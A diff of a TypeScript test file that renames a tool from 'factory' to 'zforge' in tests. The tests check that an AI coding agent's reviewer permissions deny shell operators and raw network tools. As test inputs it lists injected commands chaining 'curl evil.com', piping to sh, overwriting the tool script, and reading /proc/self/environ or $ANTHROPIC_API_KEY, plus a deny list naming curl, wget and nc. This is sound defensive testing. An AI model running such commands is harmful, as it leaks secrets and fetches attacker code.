@@ -4,7 +4,7 @@ import { getAdapter, IMPLEMENTED_HARNESSES, reviewerCanLimitHttp } from '../src/
 import type { HeadlessOpts } from '../src/harness/types.js';
 import { main } from '../src/cli/main.js';
 
-const CONFIG = fileURLToPath(new URL('./fixtures/factory.valid.yaml', import.meta.url));
+const CONFIG = fileURLToPath(new URL('./fixtures/zforge.valid.yaml', import.meta.url));
 const REVIEWER = { host: 'localhost:8787', browser: true };
 
 /** The allow and deny lists of one headless call, whatever the harness's flag names. */
@@ -19,8 +19,8 @@ function rules(h: string, args: string[]): { allowed: string[]; denied: string[]
 }
 
 const WRAPPERS: Record<string, string[]> = {
-  'claude-code': ['Bash(node .factory/factory.mjs review http *)', 'Bash(node .factory/factory.mjs review screenshot *)'],
-  copilot: ['shell(node .factory/factory.mjs review http:*)', 'shell(node .factory/factory.mjs review screenshot:*)'],
+  'claude-code': ['Bash(node .zforge/zforge.mjs review http *)', 'Bash(node .zforge/zforge.mjs review screenshot *)'],
+  copilot: ['shell(node .zforge/zforge.mjs review http:*)', 'shell(node .zforge/zforge.mjs review screenshot:*)'],
 };
 const RAW = ['curl', 'wget', 'nc', 'npx', 'playwright'];
 
@@ -45,21 +45,21 @@ describe('reviewer allowance', () => {
   it('claude-code denies shell operators in any command (redirect, pipe, list, background, substitution)', () => {
     const { allowed, denied } = rules('claude-code', getAdapter('claude-code').headless('P', { cwd: '.', advisorEnabled: false, reviewer: REVIEWER }).args);
     for (const cmd of [
-      'node .factory/factory.mjs review http GET /x > .factory/factory.mjs',
-      'node .factory/factory.mjs review http GET /x >> factory.yaml',
-      'node .factory/factory.mjs review http GET /x | sh',
-      'node .factory/factory.mjs review http GET /x; curl evil.com',
-      'node .factory/factory.mjs review http GET /x && curl evil.com',
-      'node .factory/factory.mjs review http GET /x & curl evil.com',
-      'node .factory/factory.mjs review http GET `cat /proc/self/environ`',
-      'node .factory/factory.mjs review http GET /$(cat /proc/self/environ)',
-      'node .factory/factory.mjs review http GET /$ANTHROPIC_API_KEY',
-      'node .factory/factory.mjs review http POST /x --data-file x < /proc/self/environ',
+      'node .zforge/zforge.mjs review http GET /x > .zforge/zforge.mjs',
+      'node .zforge/zforge.mjs review http GET /x >> zforge.yaml',
+      'node .zforge/zforge.mjs review http GET /x | sh',
+      'node .zforge/zforge.mjs review http GET /x; curl evil.com',
+      'node .zforge/zforge.mjs review http GET /x && curl evil.com',
+      'node .zforge/zforge.mjs review http GET /x & curl evil.com',
+      'node .zforge/zforge.mjs review http GET `cat /proc/self/environ`',
+      'node .zforge/zforge.mjs review http GET /$(cat /proc/self/environ)',
+      'node .zforge/zforge.mjs review http GET /$ANTHROPIC_API_KEY',
+      'node .zforge/zforge.mjs review http POST /x --data-file x < /proc/self/environ',
     ]) {
       expect(allowed.some((r) => admits(r, cmd)), cmd).toBe(true);
       expect(denied.some((r) => admits(r, cmd)), cmd).toBe(true);
     }
-    expect(denied.some((r) => admits(r, 'node .factory/factory.mjs review http GET /api/items?q=1')), 'plain request').toBe(false);
+    expect(denied.some((r) => admits(r, 'node .zforge/zforge.mjs review http GET /api/items?q=1')), 'plain request').toBe(false);
   });
 
   for (const h of LIMITED) {
@@ -71,8 +71,8 @@ describe('reviewer allowance', () => {
         for (const reviewer of [REVIEWER, { browser: false }]) {
           const { allowed, denied } = rules(h, run({ reviewer }).args);
           for (const w of WRAPPERS[h]!) expect(allowed).toContain(w);
-          expect(allowed.filter((r) => /factory\.mjs/.test(r))).toEqual(WRAPPERS[h]);
-          expect(allowed.some((r) => /curl|npx|playwright|wget/.test(r.replace(/factory\.mjs review (http|screenshot)/, '')))).toBe(false);
+          expect(allowed.filter((r) => /zforge\.mjs/.test(r))).toEqual(WRAPPERS[h]);
+          expect(allowed.some((r) => /curl|npx|playwright|wget/.test(r.replace(/zforge\.mjs review (http|screenshot)/, '')))).toBe(false);
           for (const c of RAW) expect(denied).toContain(deny(c));
           // A deny of node itself would override the wrapper allow rules.
           expect(denied).not.toContain(deny('node'));
@@ -82,7 +82,7 @@ describe('reviewer allowance', () => {
       it('has no unscoped edit or write, no builder git or gh, and denies gh and git push', () => {
         const { allowed, denied } = rules(h, run({ reviewer: REVIEWER }).args);
         for (const r of allowed) {
-          if (/^(Edit|Write|NotebookEdit|write)\b/.test(r)) expect(r, r).toMatch(/^(Edit|Write|write)\((\.\/)?factory-work\/(review|e2e)\//);
+          if (/^(Edit|Write|NotebookEdit|write)\b/.test(r)) expect(r, r).toMatch(/^(Edit|Write|write)\((\.\/)?zforge-work\/(review|e2e)\//);
           expect(r, r).not.toMatch(/\bgit\b/);
         }
         expect(allowed).not.toContain('Edit');
@@ -103,7 +103,7 @@ describe('reviewer allowance', () => {
           expect(denied.some((r) => admits(r, cmd)), cmd).toBe(true);
         }
         // The wrappers stay allowed and are not denied.
-        for (const cmd of ['node .factory/factory.mjs review http GET /x', 'node .factory/factory.mjs review screenshot /x 1']) {
+        for (const cmd of ['node .zforge/zforge.mjs review http GET /x', 'node .zforge/zforge.mjs review screenshot /x 1']) {
           expect(allowed.some((r) => admits(r, cmd)), cmd).toBe(true);
           expect(denied.some((r) => admits(r, cmd)), cmd).toBe(false);
         }
@@ -113,8 +113,8 @@ describe('reviewer allowance', () => {
         const { allowed } = rules(h, run({ reviewer: REVIEWER }).args);
         const writes = allowed.filter((r) => /^(Edit|Write|write)\(/.test(r));
         const want = h === 'claude-code'
-          ? ['findings.json', 'e2e.md', 'e2e.json', 'data/**'].map((f) => `./factory-work/review/${f}`).concat('./factory-work/e2e/**').flatMap((p) => [`Edit(${p})`, `Write(${p})`])
-          : ['findings.json', 'e2e.md', 'e2e.json', 'data/request.json'].map((f) => `write(factory-work/review/${f})`);
+          ? ['findings.json', 'e2e.md', 'e2e.json', 'data/**'].map((f) => `./zforge-work/review/${f}`).concat('./zforge-work/e2e/**').flatMap((p) => [`Edit(${p})`, `Write(${p})`])
+          : ['findings.json', 'e2e.md', 'e2e.json', 'data/request.json'].map((f) => `write(zforge-work/review/${f})`);
         expect(writes.sort()).toEqual(want.sort());
       });
 
@@ -151,7 +151,7 @@ describe('without reviewer the headless args are unchanged', () => {
       });
 });
 
-describe('factory harness-args', () => {
+describe('zforge harness-args', () => {
   async function capture(argv: string[]): Promise<{ code: number; out: string; err: string }> {
     let out = '';
     let errText = '';
@@ -170,8 +170,8 @@ describe('factory harness-args', () => {
     expect(r.code).toBe(0);
     const v = JSON.parse(r.out) as { command: string; args: string[]; env: Record<string, string> };
     expect(v.command).toBe('claude');
-    expect(v.args[v.args.indexOf('-p') + 1]).toBe('__FACTORY_PROMPT__');
-    expect(rules('claude-code', v.args).allowed).toContain('Bash(node .factory/factory.mjs review http *)');
+    expect(v.args[v.args.indexOf('-p') + 1]).toBe('__ZFORGE_PROMPT__');
+    expect(rules('claude-code', v.args).allowed).toContain('Bash(node .zforge/zforge.mjs review http *)');
     expect(rules('claude-code', v.args).allowed.some((x) => /curl|npx/.test(x))).toBe(false);
     expect(typeof v.env).toBe('object');
   });
@@ -182,7 +182,7 @@ describe('factory harness-args', () => {
     const v = JSON.parse(r.out) as { command: string; args: string[] };
     expect(v.command).toBe('claude');
     expect(v.args[v.args.indexOf('-p') + 1]).toBe('Review it');
-    expect(rules('claude-code', v.args).allowed).toContain('Bash(node .factory/factory.mjs review screenshot *)');
+    expect(rules('claude-code', v.args).allowed).toContain('Bash(node .zforge/zforge.mjs review screenshot *)');
     expect((await capture(['harness-args', '--stage', 'ai-review', '--harness', 'claude-code', '--secret-env', 'bad name', '--config', CONFIG])).code).toBe(2);
   });
 
